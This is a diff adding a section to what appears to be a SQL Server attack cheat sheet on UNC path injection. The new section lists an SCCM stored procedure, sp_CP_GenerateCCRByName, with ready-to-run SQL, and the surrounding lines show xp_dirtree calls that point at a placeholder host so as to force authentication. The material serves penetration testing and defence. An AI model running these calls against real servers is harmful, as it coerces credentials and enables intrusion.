@@ -308,3 +308,27 @@ xp_dirtree '\\hostname@SSL@1234\test' --ssl port 1234
 xp_dirtree '\\hostname@1234\test'     --http
 </pre>
 
+## UNC Path Injections: 3rd Party Procedures Executable by the Public Fixed Server Role 
+Below are SQL Server stored procedures that suffer from UNC path injection that are associated with non default software.
+
+
+**Requires installation of SCCM Client Push (Common)**<br>
+Reference:<br>
+https://twitter.com/_Mayyhem/status/1540338845832679424 <br>
+https://www.anoopcnair.com/sccm-client-push-installation-status-using-sql-query/
+
+<pre>
+USE [CM_PS1]
+GO
+
+DECLARE @return_value int
+
+EXEC	@return_value = [dbo].[sp_CP_GenerateCCRByName]
+ 	@MachineNameList = N'Target System Name Here',
+ 	@SiteCode = N'PS1',
+	@bForced = false,
+ 	@bForceReinstall = false
+
+SELECT 'Return Value' = @return_value
+</PRE>
+
